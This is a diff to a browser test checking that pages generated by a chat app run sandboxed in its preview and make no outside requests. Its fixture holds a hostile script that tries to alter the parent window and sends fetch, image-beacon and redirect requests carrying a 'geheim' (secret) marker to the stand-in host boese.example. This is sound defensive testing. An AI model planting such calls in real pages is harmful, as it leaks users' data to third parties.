@@ -1,6 +1,7 @@
 // The files a chat made, below its answer (setup/ui/vorschau.js), in Chrome with the stand-in service.
 import assert from "node:assert/strict"
 import fs from "node:fs"
+import http from "node:http"
 import os from "node:os"
 import path from "node:path"
 import test from "node:test"
@@ -102,14 +103,21 @@ test("a page the chat made: small without its scripts, large it calculates – a
         `<h1 id=h>vorher</h1><script>document.getElementById("h").textContent = "gerechnet " + 6 * 7
          try { parent.document.title = "gekapert" } catch (e) {} try { fetch("https://boese.example/f") } catch (e) {}
          new Image().src = "https://boese.example/b"; setTimeout(() => { location.href = "https://boese.example/weg?geheim" }, 1000)</script>` }))
-      await page.goto(`http://127.0.0.1:${srv.port}/__brain/chat?session=ses_custom`)
-      await page.waitForSelector(".vs-mini")
-      await page.waitForTimeout(400)
-      const text = async (sel) => { const f = await (await page.$(sel)).contentFrame(); return f.textContent("#h", { timeout: 2000 }) }
+      // as in the app: the window (another port) holds the chat, the chat holds the page (Beta 294: 'self'
+      // as the only allowed ancestor kept it grey)
+      const outer = http.createServer((q, r) => { r.setHeader("content-type", "text/html"); r.end(`<iframe style="width:880px;height:860px" src="http://127.0.0.1:${srv.port}/__brain/chat?session=ses_custom"></iframe>`) })
+      await new Promise((ok) => outer.listen(0, "127.0.0.1", ok))
+      t.after(() => outer.close())
+      const top = page
+      await top.goto(`http://127.0.0.1:${outer.address().port}/`)
+      const chat = await (await top.waitForSelector("iframe")).contentFrame()
+      await chat.waitForSelector(".vs-mini")
+      await top.waitForTimeout(400)
+      const text = async (sel) => { const f = await (await chat.$(sel)).contentFrame(); return f.textContent("#h", { timeout: 2000 }) }
       assert.equal(await text(".vs-mini"), "vorher")
-      await page.click(".vs-view")
-      await page.waitForSelector(".vs-seite")
-      const f = await (await page.$(".vs-seite")).contentFrame()
+      await chat.click(".vs-view")
+      await chat.waitForSelector(".vs-seite")
+      const f = await (await chat.$(".vs-seite")).contentFrame()
       await f.waitForFunction(() => document.getElementById("h").textContent === "gerechnet 42", null, { timeout: 900, polling: 20 })
       await page.waitForTimeout(1500)
       assert.deepEqual(out, [], "nothing leaves the device")
